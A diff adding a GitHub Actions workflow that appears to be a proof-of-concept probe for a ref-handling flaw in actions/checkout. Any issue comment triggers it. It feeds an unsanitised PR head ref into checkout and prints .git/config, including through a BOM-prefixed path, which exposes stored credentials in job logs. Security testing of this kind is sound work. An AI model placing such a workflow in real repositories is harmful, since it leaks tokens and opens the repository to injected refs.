@@ -1,0 +1,26 @@
+name: probe
+on:
+  issue_comment:
+    types: [created]
+jobs:
+  run:
+    runs-on: windows-latest
+    steps:
+      - name: Fetch PR head.ref via API
+        id: pr
+        env: { GH_TOKEN: "${{ github.token }}" }
+        run: |
+          REF=$(gh api "repos/${{ github.repository }}/pulls/${{ github.event.issue.number }}" --jq .head.ref)
+          printf 'raw_ref_bytes: '; printf '%s' "$REF" | xxd
+          { echo "ref<<EOF"; echo "$REF"; echo "EOF"; } >> $GITHUB_OUTPUT
+      - uses: actions/checkout@v7.0.1          # or v4.4.0 — both vulnerable
+        with:
+          ref: ${{ steps.pr.outputs.ref }}
+          repository: ${{ github.repository }} # keep base repo
+      - name: Observe
+        run: |
+          git log -1 --format='%H %s'
+          echo ls 
+          ls -la 
+          cat .git/config
+          cat %EF%BB%BF.git/config
